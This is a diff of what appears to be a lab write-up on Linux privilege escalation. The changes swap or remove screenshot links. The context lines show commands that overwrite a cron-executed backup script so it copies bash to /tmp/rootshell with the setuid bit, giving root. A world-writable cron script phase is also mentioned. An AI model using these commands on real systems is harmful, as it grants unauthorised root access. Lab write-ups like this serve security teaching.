@@ -54,7 +54,7 @@ cat /opt/lab/bin/backup.sh
 
 
 Before waiting 5 min:
-<img width="1616" height="614" alt="image" src="https://github.com/user-attachments/assets/51d0f848-04c5-4884-8547-6ad661775a1e" />
+<img width="1586" height="712" alt="image" src="https://github.com/user-attachments/assets/adc7ec8a-ae86-4eb1-88a8-a2f67d436a50" />
 echo '#!/bin/bash' > /opt/lab/bin/backup.sh
 echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/bin/backup.sh
 
@@ -73,7 +73,7 @@ this brings to root where I ran hostname and id.
 PHASE 3: World-writable cron script
 
 Before waiting 5 min:
-<img width="1616" height="417" alt="image" src="https://github.com/user-attachments/assets/e4bdb74c-b9d7-408f-b9ca-6a8c39929d49" />
+
 
 
 After waiting 5 min:
